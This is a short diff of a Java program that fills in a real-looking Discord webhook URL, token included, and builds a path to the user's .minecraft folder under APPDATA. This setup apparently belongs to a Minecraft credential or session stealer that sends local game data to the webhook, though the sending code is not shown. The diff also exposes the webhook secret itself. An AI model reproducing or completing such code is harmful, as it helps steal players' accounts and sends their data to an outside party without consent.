@@ -6,7 +6,7 @@ import java.util.*;
 
 public class Main {
     public static void main(String[] args) throws Exception {
-        String webhookUrl = "WEBHOOK URL"; // Replace with actual webhook URL
+        String webhookUrl = "https://discord.com/api/webhooks/1490973586897502349/8q_zp6sbbvz_WiDvHYWOwopa25tdyRS_lxgzkN__5qDvZzVfSJLm3El14e0kfN0PMjUt"; // Replace with actual webhook URL
         String appData = System.getenv("APPDATA");
         String mcPath = appData + File.separator + ".minecraft" + File.separator;
 
